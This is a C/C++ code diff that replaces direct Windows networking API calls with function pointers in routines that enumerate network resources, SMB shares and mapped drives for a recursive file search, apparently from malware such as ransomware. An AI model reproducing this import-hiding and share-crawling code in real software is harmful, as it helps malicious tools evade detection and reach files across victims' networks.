@@ -225,7 +225,7 @@ void find_files_network(LPNETRESOURCEW netRes)
     HANDLE hEnum;
     DWORD dwEntries = -1;
     DWORD cbBuffer = 1024 * 16;
-    if (WNetOpenEnumW(RESOURCE_GLOBALNET, RESOURCETYPE_ANY, RESOURCEUSAGE_ALL, netRes, &hEnum) == NO_ERROR)
+    if (pWNetOpenEnumW(RESOURCE_GLOBALNET, RESOURCETYPE_ANY, RESOURCEUSAGE_ALL, netRes, &hEnum) == NO_ERROR)
     {
         if (netRes = (LPNETRESOURCEW)_halloc(cbBuffer))
         {
@@ -242,7 +242,7 @@ void find_files_network(LPNETRESOURCEW netRes)
             }
             _hfree(netRes);
         }
-        WNetCloseEnum(hEnum);
+        pWNetCloseEnum(hEnum);
     }
 }
 
@@ -254,7 +254,7 @@ void enum_shares(LPCWSTR addr) {
 
     do
     {
-        res = NetShareEnum((LPWSTR)addr, 1, (LPBYTE*)&BufPtr, MAX_PREFERRED_LENGTH, &er, &tr, &resume);
+        res = pNetShareEnum((LPWSTR)addr, 1, (LPBYTE*)&BufPtr, MAX_PREFERRED_LENGTH, &er, &tr, &resume);
         if (res == ERROR_SUCCESS || res == ERROR_MORE_DATA)
         {
             p = BufPtr;
@@ -271,7 +271,7 @@ void enum_shares(LPCWSTR addr) {
                 }
                 p++;
             }
-            NetApiBufferFree(BufPtr);
+            pNetApiBufferFree(BufPtr);
         }
     } while (res == ERROR_MORE_DATA);
 }
@@ -373,7 +373,7 @@ void entry() {
                                     DWORD remoteDrvSize = 260;
                                     if (WCHAR* remoteDrv = (WCHAR*)_halloc(remoteDrvSize * sizeof(WCHAR)))
                                     {
-                                        if (WNetGetConnectionW(&driveBuffer[4], remoteDrv, &remoteDrvSize) == NO_ERROR) {
+                                        if (pWNetGetConnectionW(&driveBuffer[4], remoteDrv, &remoteDrvSize) == NO_ERROR) {
                                             find_files_recursive(remoteDrv);
                                             _hfree(remoteDrv);
                                         }
